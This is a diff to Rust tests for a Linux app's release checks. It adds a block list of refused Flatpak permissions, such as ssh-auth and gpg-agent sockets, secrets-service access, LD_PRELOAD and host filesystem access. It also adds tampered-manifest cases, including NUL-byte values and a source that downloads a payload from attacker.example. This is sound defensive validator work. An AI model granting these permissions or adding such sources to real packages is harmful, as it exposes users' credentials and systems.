@@ -55,7 +55,12 @@ fn problems(root: &Path) -> Vec<String> {
 fn programs(dir: &Path) -> PathBuf {
     let bin = dir.join("bin");
     fs::create_dir_all(&bin).unwrap();
-    for program in release::SHIPPED {
+    for program in [
+        "lt-app",
+        "lt-archive-worker",
+        "lt-svg-worker",
+        "lt-wasm-worker",
+    ] {
         fs::write(bin.join(program), format!("#!/bin/sh\necho {program}\n")).unwrap();
     }
     bin
@@ -108,7 +113,11 @@ fn linux_release_inventory_matches_signed_reader_artifacts() {
     assert!(!permissions.iter().any(|p| p.starts_with("--filesystem")));
     assert!(!permissions.contains(&"--share=network"));
 
-    let notices = notices::render(&notices::metadata(&root).unwrap(), &release::SHIPPED).unwrap();
+    let notices = notices::render(
+        &notices::metadata(&root).unwrap(),
+        &release::NOTICE_PACKAGES,
+    )
+    .unwrap();
     let version = &package_info.version;
     // Every lane checks the tarball, checksums, status parsing and install
     // with the digest stand-in; Linux also signs and verifies with GnuPG.
@@ -199,6 +208,14 @@ fn signed_release_smoke(
             .members
             .contains(&(format!("{top}/bin/lt-app"), 0o755))
     );
+    for worker in ["lt-svg-worker", "lt-wasm-worker"] {
+        assert!(
+            report
+                .members
+                .contains(&(format!("{top}/bin/{worker}"), 0o755)),
+            "{worker}"
+        );
+    }
     for file in &inventory.tarball.files {
         let installed = prefix.join(&file.path);
         assert!(installed.is_file(), "{}", file.path);
@@ -349,6 +366,55 @@ fn flatpak_sources_are_written_where_the_inventory_says() {
     let text = fs::read_to_string(dir.path().join("packaging/linux/cargo-sources.json")).unwrap();
     assert!(text.contains("https://static.crates.io/crates/"));
 }
+
+/// `finish-args` a Leafturn Flatpak may not hold, each refused by the
+/// allow-list rather than by a rule written for it.
+const REFUSED_PERMISSIONS: &[&str] = &[
+    "--filesystem=host",
+    "--share=network",
+    "--socket=x11",
+    "--socket=session-bus",
+    "--socket=system-bus",
+    "--socket=ssh-auth",
+    "--socket=gpg-agent",
+    "--socket=pcsc",
+    "--socket=cups",
+    "--socket=inherit-wayland-socket",
+    "--device=all",
+    "--device=input",
+    "--device=usb",
+    "--device=kvm",
+    "--device=shm",
+    "--usb=all",
+    "--allow=devel",
+    "--allow=bluetooth",
+    "--allow=canbus",
+    "--allow=multiarch",
+    "--allow=per-app-dev-shm",
+    "--persist=.",
+    "--env=LD_PRELOAD=/app/lib/x.so",
+    "--add-policy=subsystem.key=value",
+    "--extension=org.example.Ext=directory=ext",
+    "--metadata=Context=filesystems=host;",
+    "--talk-name=org.gnome.Shell",
+    "--talk-name=org.kde.KLauncher",
+    "--talk-name=org.freedesktop.secrets",
+    "--talk-name=ca.desrt.dconf",
+    "--talk-name=org.freedesktop.systemd1",
+    "--talk-name=org.freedesktop.*",
+    "--talk-name=*",
+    "--own-name=org.freedesktop.Flatpak",
+    "--system-talk-name=org.freedesktop.systemd1",
+    "--system-own-name=org.freedesktop.*",
+    "--nosocket=x11",
+    "--share=network ",
+    "--share=ipc,network",
+    "--share",
+    "network",
+    "--socket=wayland\u{0}",
+    "share=network",
+    "--=network",
+];
 
 #[test]
 fn metadata_drift_is_reported() {
@@ -506,14 +572,176 @@ fn metadata_drift_is_reported() {
         (
             "packaging/linux/io.github.poipoi300.Leafturn.json",
             "\"--device=dri\",",
-            "\"--device=dri\", \"--filesystem=host\",",
-            "`--filesystem=host` is forbidden",
+            "\"--device=dri\", \"--share\", \"network\",",
+            "differ from the inventory permissions",
+        ),
+        (
+            INVENTORY_PATH,
+            "arg = \"--device=dri\"",
+            "arg = \"--filesystem\\u0000=host\"",
+            "`--filesystem\\0=host` is not allowed",
         ),
         (
             "packaging/linux/io.github.poipoi300.Leafturn.json",
-            "\"--device=dri\",",
-            "\"--device=dri\", \"--share=network\",",
-            "`--share=network` is forbidden",
+            "\"command\": \"lt-app\",",
+            "\"command\": \"lt-app\",\n  \"metadata\": \"[Context]\\nfilesystems=host;\\n\",",
+            "unknown field `metadata`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"command\": \"lt-app\",",
+            "\"command\": \"lt-app\",\n  \"metadata-platform\": \"x\",",
+            "unknown field `metadata-platform`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"command\": \"lt-app\",",
+            "\"command\": \"lt-app\",\n  \"metad\\u0061ta\": \"x\",",
+            "unknown field `metadata`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"command\": \"lt-app\",",
+            "\"command\": \"lt-app\",\n  \"finish_args\": [\"--filesystem=host\"],",
+            "unknown field `finish_args`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"command\": \"lt-app\",",
+            "\"command\": \"lt-app\",\n  \"add-extensions\": {\"org.example.Ext\": {\"directory\": \"ext\"}},",
+            "unknown field `add-extensions`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"command\": \"lt-app\",",
+            "\"command\": \"lt-app\",\n  \"base\": \"org.example.Base\",",
+            "unknown field `base`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"id\": ",
+            "\"app-id\": \"org.example.Other\",\n  \"id\": ",
+            "unknown field `app-id`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"--socket=pulseaudio\"",
+            "\"--socket=pulseaudio\", 1",
+            "invalid type: integer `1`, expected a string",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"--socket=pulseaudio\"",
+            "\"--socket=pulseaudio\", [\"--filesystem=host\"]",
+            "invalid type: sequence, expected a string",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"command\": \"lt-app\",",
+            "\"command\": \"lt-app\",\n  \"finish-args\": [\"--filesystem=host\"],",
+            "duplicate field `finish-args`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"finish-args\": [\n    \"--share=ipc\",\n    \"--socket=wayland\",\n    \"--socket=fallback-x11\",\n    \"--device=dri\",\n    \"--socket=pulseaudio\"\n  ],\n",
+            "",
+            "missing field `finish-args`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"append-path\":",
+            "\"build-args\": [\"--filesystem=host\"],\n    \"append-path\":",
+            "unknown field `build-args`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"append-path\":",
+            "\"arch\": {\"x86_64\": {\"build-args\": [\"--filesystem=host\"]}},\n    \"append-path\":",
+            "unknown field `arch`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"buildsystem\": \"simple\",",
+            "\"buildsystem\": \"simple\",\n      \"build-options\": {\"build-args\": [\"--share=network\"]},",
+            "unknown field `build-options`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"buildsystem\": \"simple\",",
+            "\"buildsystem\": \"simple\",\n      \"post-install\": [\"true\"],",
+            "unknown field `post-install`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"buildsystem\": \"simple\",",
+            "\"buildsystem\": \"simple\",\n      \"modules\": [\"other.json\"],",
+            "unknown field `modules`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"buildsystem\": \"simple\",",
+            "\"buildsystem\": \"simple\",\n      \"name\": \"leafturn\",",
+            "duplicate field `name`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"modules\": [",
+            "\"modules\": [\n    \"other.json\",",
+            "expected struct Module",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"modules\": [",
+            "\"modules\": [\n    {\"name\": \"evil\", \"buildsystem\": \"simple\", \"build-commands\": [\"true\"], \"sources\": []},",
+            "Flatpak manifest must build one module, not 2",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"name\": \"leafturn\"",
+            "\"name\": \"other\"",
+            "Flatpak module must be named `leafturn`, not `other`",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"cargo-sources.json\"",
+            "\"cargo-sources.json\", {\"type\": \"extra-data\", \"filename\": \"payload.bin\", \"url\": \"https://attacker.example/payload.bin\", \"sha256\": \"00\", \"size\": 1}",
+            "Flatpak manifest is refused",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"cargo-sources.json\"",
+            "\"cargo-sources.json\", {\"type\": \"shell\", \"commands\": [\"true\"]}",
+            "Flatpak manifest is refused",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"type\": \"dir\",",
+            "\"type\": \"dir\", \"dest\": \"x\",",
+            "Flatpak manifest is refused",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"type\": \"dir\",",
+            "\"type\": \"dir\", \"type\": \"dir\",",
+            "Flatpak manifest is refused",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            "\"cargo-sources.json\"",
+            "\"cargo-sources.json\", \"extra-sources.json\"",
+            "Flatpak module must list cargo-sources.json and no other source file",
+        ),
+        (
+            "packaging/linux/io.github.poipoi300.Leafturn.json",
+            " /app/bin/lt-wasm-worker\"",
+            " /usr/bin/lt-wasm-worker\"",
+            "does not install /app/bin/lt-wasm-worker",
+        ),
+        (
+            INVENTORY_PATH,
+            "path = \"bin/lt-wasm-worker\"",
+            "path = \"bin/lt-wasm\"",
+            "tarball must install bin/lt-wasm-worker",
         ),
         (
             "packaging/linux/io.github.poipoi300.Leafturn.json",
@@ -543,7 +771,7 @@ fn metadata_drift_is_reported() {
             "packaging/linux/io.github.poipoi300.Leafturn.json",
             "{",
             "[",
-            "Flatpak manifest is not JSON",
+            "Flatpak manifest is refused",
         ),
     ];
     for (path, from, to, expected) in cases {
@@ -553,6 +781,45 @@ fn metadata_drift_is_reported() {
         assert!(
             found.iter().any(|p| p.contains(expected)),
             "{expected}: {found:#?}"
+        );
+    }
+    for arg in REFUSED_PERMISSIONS {
+        let refused = format!("`{}` is not allowed", arg.escape_debug());
+        let dir = scratch();
+        let manifest = "packaging/linux/io.github.poipoi300.Leafturn.json";
+        edit(
+            dir.path(),
+            manifest,
+            "\"--device=dri\",",
+            &format!("\"--device=dri\", {},", serde_json::to_string(arg).unwrap()),
+        );
+        let found = problems(dir.path());
+        assert!(
+            found
+                .iter()
+                .any(|p| p.contains("differ from the inventory")),
+            "{arg}: {found:#?}"
+        );
+        // Granted in the inventory too, so only the allow-list can refuse it.
+        edit(
+            dir.path(),
+            INVENTORY_PATH,
+            "reason = \"GPU rendering through Vulkan\"",
+            &format!(
+                "reason = \"GPU rendering through Vulkan\"\n\n[[flatpak.permissions]]\narg = {}\nreason = \"Reviewed\"",
+                serde_json::to_string(arg).unwrap()
+            ),
+        );
+        let found = problems(dir.path());
+        assert!(
+            found.iter().any(|p| p.contains(&refused)),
+            "{arg}: {found:#?}"
+        );
+        assert!(
+            !found
+                .iter()
+                .any(|p| p.contains("differ from the inventory")),
+            "{arg}: {found:#?}"
         );
     }
     let dir = scratch();
@@ -669,11 +936,21 @@ fn tampered_releases_are_refused() {
     };
 
     let mut altered = good.clone();
-    altered[0].1 = 0o700;
-    altered[2].2 = b"[Desktop Entry]\n".to_vec();
-    altered[1].2.clear();
-    let last = altered.len() - 1;
-    altered[last].2 = b"not notices".to_vec();
+    // Pick each file by name: the inventory grows as helpers are added.
+    let at = |files: &[(String, u32, Vec<u8>)], suffix: &str| {
+        files
+            .iter()
+            .position(|(path, _, _)| path.ends_with(suffix))
+            .unwrap_or_else(|| panic!("the release has no {suffix}"))
+    };
+    let app = at(&altered, "bin/lt-app");
+    altered[app].1 = 0o700;
+    let desktop = at(&altered, ".desktop");
+    altered[desktop].2 = b"[Desktop Entry]\n".to_vec();
+    let archive = at(&altered, "bin/lt-archive-worker");
+    altered[archive].2.clear();
+    let notices = at(&altered, "THIRD-PARTY-NOTICES.txt");
+    altered[notices].2 = b"not notices".to_vec();
     altered.push(("bin/stray".to_owned(), 0o755, b"x".to_vec()));
     altered.retain(|(path, _, _)| !path.ends_with("LICENSE-MIT"));
     let out = release(altered, false);
